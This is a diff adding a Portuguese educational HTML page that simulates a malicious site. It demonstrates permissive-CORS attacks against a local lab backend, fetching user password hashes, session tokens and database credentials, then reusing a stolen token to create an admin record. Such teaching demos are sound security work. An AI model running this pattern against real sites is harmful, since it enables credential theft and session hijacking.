@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="pt">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Teste CORS - Site Malicioso</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 800px;
+            margin: 50px auto;
+            padding: 20px;
+            background: #f5f5f5;
+        }
+
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        }
+
+        h1 {
+            color: #d32f2f;
+        }
+
+        button {
+            background: #d32f2f;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            margin: 10px 5px;
+        }
+
+        button:hover {
+            background: #b71c1c;
+        }
+
+        .result {
+            margin-top: 20px;
+            padding: 15px;
+            background: #f5f5f5;
+            border-radius: 4px;
+            white-space: pre-wrap;
+            font-family: monospace;
+            font-size: 12px;
+        }
+
+        .success {
+            background: #c8e6c9;
+            color: #2e7d32;
+        }
+
+        .error {
+            background: #ffcdd2;
+            color: #c62828;
+        }
+
+        .warning {
+            background: #fff9c4;
+            color: #f57f17;
+            padding: 15px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+        }
+
+        .info {
+            background: #e3f2fd;
+            color: #1565c0;
+            padding: 15px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <h1>🚨 Teste de CORS Permissivo</h1>
+
+        <div class="warning">
+            <strong>⚠️ AVISO:</strong> Este é um site "malicioso" simulado para demonstrar vulnerabilidades de CORS.
+            <br>Apenas para fins educacionais!
+        </div>
+
+        <div class="info">
+            <strong>📍 Origem deste site:</strong> <code id="current-origin"></code><br>
+            <strong>🎯 Alvo:</strong> <code id="target-url">http://localhost:5002</code> <span
+                id="target-label">(Backend Vulnerável)</span>
+            <br><br>
+            <strong>Escolher Alvo:</strong><br>
+            <label style="margin-right: 20px; cursor: pointer;">
+                <input type="radio" name="backend" value="vulnerable" checked onchange="switchBackend(this.value)">
+                Backend Vulnerável (porta 5002)
+            </label>
+            <label style="cursor: pointer;">
+                <input type="radio" name="backend" value="secure" onchange="switchBackend(this.value)">
+                Backend Seguro (porta 5001)
+            </label>
+        </div>
+
+        <h2>Testes de Ataque CORS</h2>
+
+        <button onclick="testGetUsers()">1. Roubar Lista de Utilizadores</button>
+        <button onclick="testGetSessions()">2. Roubar Sessões Ativas</button>
+        <button onclick="testGetConfig()">3. Roubar Configuração</button>
+        <button onclick="testCreateVehicle()">4. Criar Veículo Malicioso</button>
+        <button onclick="testAll()">▶️ Executar Todos os Testes</button>
+
+        <div id="result" class="result"></div>
+    </div>
+
+    <script>
+        // Mostrar origem atual
+        document.getElementById('current-origin').textContent = window.location.origin;
+
+        const VULNERABLE_API = 'http://localhost:5002/api';
+        const SECURE_API = 'http://localhost:5001/api';
+        let CURRENT_API = VULNERABLE_API; // API atualmente selecionada
+
+        function switchBackend(type) {
+            if (type === 'vulnerable') {
+                CURRENT_API = VULNERABLE_API;
+                document.getElementById('target-url').textContent = 'http://localhost:5002';
+                document.getElementById('target-label').textContent = '(Backend Vulnerável)';
+                document.getElementById('target-label').style.color = '#c62828';
+            } else {
+                CURRENT_API = SECURE_API;
+                document.getElementById('target-url').textContent = 'http://localhost:5001';
+                document.getElementById('target-label').textContent = '(Backend Seguro)';
+                document.getElementById('target-label').style.color = '#2e7d32';
+            }
+            clearLog();
+            log(`✅ Alvo alterado para: ${CURRENT_API}\n`);
+        }
+
+        function log(message, type = 'info') {
+            const resultDiv = document.getElementById('result');
+            const timestamp = new Date().toLocaleTimeString();
+            resultDiv.textContent += `[${timestamp}] ${message}\n`;
+
+            if (type === 'success') {
+                resultDiv.className = 'result success';
+            } else if (type === 'error') {
+                resultDiv.className = 'result error';
+            } else {
+                resultDiv.className = 'result';
+            }
+
+            // Scroll to bottom
+            resultDiv.scrollTop = resultDiv.scrollHeight;
+        }
+
+        function clearLog() {
+            document.getElementById('result').textContent = '';
+        }
+
+        async function testGetUsers() {
+            clearLog();
+            log('🔍 Teste 1: A tentar roubar lista de utilizadores...\n');
+
+            try {
+                const response = await fetch(`${CURRENT_API}/users`);
+
+                if (response.ok) {
+                    const users = await response.json();
+                    log('✅ SUCESSO! CORS Permissivo permitiu o acesso!', 'success');
+                    log(`\n📊 Dados roubados (${users.length} utilizadores):\n`);
+
+                    users.forEach(user => {
+                        log(`  👤 ${user.username}`);
+                        log(`     Password: ${user.password_hash} ⚠️`);
+                        log(`     Email: ${user.email}`);
+                        log(`     Role: ${user.role}\n`);
+                    });
+
+                    log('\n🚨 VULNERABILIDADE CONFIRMADA!');
+                    log('Site malicioso conseguiu aceder a dados sensíveis!');
+                } else {
+                    log(`❌ Erro: ${response.status} ${response.statusText}`, 'error');
+                }
+            } catch (error) {
+                log(`❌ Erro CORS: ${error.message}`, 'error');
+                log('✅ CORS bloqueou o acesso (comportamento seguro)');
+            }
+        }
+
+        async function testGetSessions() {
+            clearLog();
+            log('🔍 Teste 2: A tentar roubar sessões ativas...\n');
+
+            try {
+                const response = await fetch(`${CURRENT_API}/debug/sessions`);
+
+                if (response.ok) {
+                    const sessions = await response.json();
+                    const tokens = Object.keys(sessions);
+
+                    log('✅ SUCESSO! CORS Permissivo permitiu o acesso!', 'success');
+                    log(`\n📊 Sessões roubadas (${tokens.length} tokens):\n`);
+
+                    tokens.slice(0, 5).forEach(token => {
+                        const session = sessions[token];
+                        log(`  🔑 Token: ${token}`);
+                        log(`     User: ${session.username} (${session.role})\n`);
+                    });
+
+                    if (tokens.length > 5) {
+                        log(`  ... e mais ${tokens.length - 5} tokens\n`);
+                    }
+
+                    log('\n🚨 VULNERABILIDADE CONFIRMADA!');
+                    log('Atacante pode fazer Session Hijacking!');
+                } else {
+                    log(`❌ Erro: ${response.status} ${response.statusText}`, 'error');
+                }
+            } catch (error) {
+                log(`❌ Erro CORS: ${error.message}`, 'error');
+                log('✅ CORS bloqueou o acesso (comportamento seguro)');
+            }
+        }
+
+        async function testGetConfig() {
+            clearLog();
+            log('🔍 Teste 3: A tentar roubar configuração...\n');
+
+            try {
+                const response = await fetch(`${CURRENT_API}/debug/config`);
+
+                if (response.ok) {
+                    const config = await response.json();
+
+                    log('✅ SUCESSO! CORS Permissivo permitiu o acesso!', 'success');
+                    log('\n📊 Configuração roubada:\n');
+                    log('  🗄️ Base de Dados:');
+                    log(`     Host: ${config.database.host}`);
+                    log(`     User: ${config.database.user}`);
+                    log(`     Password: ${config.database.password} ⚠️`);
+                    log(`     Database: ${config.database.database}\n`);
+
+                    log('\n🚨 VULNERABILIDADE CRÍTICA!');
+                    log('Atacante pode aceder diretamente à base de dados!');
+                } else {
+                    log(`❌ Erro: ${response.status} ${response.statusText}`, 'error');
+                }
+            } catch (error) {
+                log(`❌ Erro CORS: ${error.message}`, 'error');
+                log('✅ CORS bloqueou o acesso (comportamento seguro)');
+            }
+        }
+
+        async function testCreateVehicle() {
+            clearLog();
+            log('🔍 Teste 4: A tentar criar veículo malicioso...\n');
+            log('⚠️ Nota: Este teste requer um token válido\n');
+
+            // Primeiro, tentar roubar um token
+            try {
+                const sessionsResponse = await fetch(`${CURRENT_API}/debug/sessions`);
+
+                if (sessionsResponse.ok) {
+                    const sessions = await sessionsResponse.json();
+                    const tokens = Object.keys(sessions);
+
+                    if (tokens.length > 0) {
+                        const stolenToken = tokens[0];
+                        log(`✅ Token roubado: ${stolenToken}\n`);
+
+                        // Tentar criar veículo com token roubado
+                        const createResponse = await fetch(`${CURRENT_API}/admin/vehicles`, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                                'Authorization': stolenToken
+                            },
+                            body: JSON.stringify({
+                                brand: 'MALICIOUS',
+                                model: 'CORS Attack',
+                                year: 2024,
+                                price: 666,
+                                description: 'Criado por site malicioso via CORS!'
+                            })
+                        });
+
+                        if (createResponse.ok) {
+                            const result = await createResponse.json();
+                            log('✅ SUCESSO! Veículo malicioso criado!', 'success');
+                            log(`   ID: ${result.id}\n`);
+                            log('\n🚨 VULNERABILIDADE CRÍTICA!');
+                            log('Site malicioso conseguiu:');
+                            log('  1. Roubar token de sessão');
+                            log('  2. Criar veículo usando token roubado');
+                            log('  3. Tudo via CORS permissivo!');
+                        } else {
+                            log(`❌ Erro ao criar: ${createResponse.status}`, 'error');
+                        }
+                    } else {
+                        log('⚠️ Nenhuma sessão ativa encontrada');
+                    }
+                } else {
+                    log('❌ Não foi possível roubar tokens', 'error');
+                }
+            } catch (error) {
+                log(`❌ Erro CORS: ${error.message}`, 'error');
+                log('✅ CORS bloqueou o acesso (comportamento seguro)');
+            }
+        }
+
+        async function testAll() {
+            clearLog();
+            log('🚀 Executando TODOS os testes de CORS...\n');
+            log('='.repeat(60) + '\n');
+
+            await testGetUsers();
+            await new Promise(resolve => setTimeout(resolve, 2000));
+
+            log('\n' + '='.repeat(60) + '\n');
+            await testGetSessions();
+            await new Promise(resolve => setTimeout(resolve, 2000));
+
+            log('\n' + '='.repeat(60) + '\n');
+            await testGetConfig();
+            await new Promise(resolve => setTimeout(resolve, 2000));
+
+            log('\n' + '='.repeat(60) + '\n');
+            await testCreateVehicle();
+
+            log('\n' + '='.repeat(60));
+            log('\n✅ Todos os testes concluídos!');
+        }
+
+        // Teste automático ao carregar (opcional)
+        window.addEventListener('load', () => {
+            log('Página carregada. Clique nos botões para testar CORS.\n');
+            log(`Origem: ${window.location.origin}`);
+            log(`Alvo: ${CURRENT_API}\n`);
+        });
+    </script>
+</body>
+
+</html>
